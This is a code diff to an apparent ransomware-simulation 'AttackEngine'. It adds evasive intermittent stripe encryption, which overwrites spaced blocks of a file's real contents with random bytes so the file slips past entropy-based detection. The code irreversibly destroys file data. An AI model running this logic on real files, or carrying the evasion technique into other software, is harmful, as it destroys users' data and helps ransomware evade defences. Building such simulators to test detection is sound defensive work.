@@ -149,9 +149,27 @@ class AttackEngine:
 
                     # Encrypt: overwrite with high-entropy random bytes
                     try:
-                        original_size = safe_path.stat().st_size if safe_path.exists() else 4096
+                        raw_orig = safe_path.read_bytes() if safe_path.exists() else b""
+                        original_size = len(raw_orig) if raw_orig else 4096
                         write_size = max(original_size, 1024)  # minimum 1KB
-                        encrypted_data = os.urandom(write_size)
+                        if (
+                            self.profile.partial_stride_bytes > 0
+                            and self.profile.partial_block_bytes > 0
+                            and raw_orig
+                        ):
+                            # Evasive intermittent stripe encryption: leave plaintext
+                            # intervals intact while overwriting striped blocks at offset
+                            buf = bytearray(raw_orig.ljust(write_size, b"\x00"))
+                            blk = min(self.profile.partial_block_bytes, len(buf))
+                            stride = max(blk + 1, self.profile.partial_stride_bytes)
+                            pos = min(1024, max(0, len(buf) - blk))
+                            while pos < len(buf):
+                                end = min(len(buf), pos + blk)
+                                buf[pos:end] = os.urandom(end - pos)
+                                pos += stride
+                            encrypted_data = bytes(buf)
+                        else:
+                            encrypted_data = os.urandom(write_size)
                         # Hook: capture pre-write content for Stage 10 journaling
                         if self.on_before_encrypt is not None:
                             try:
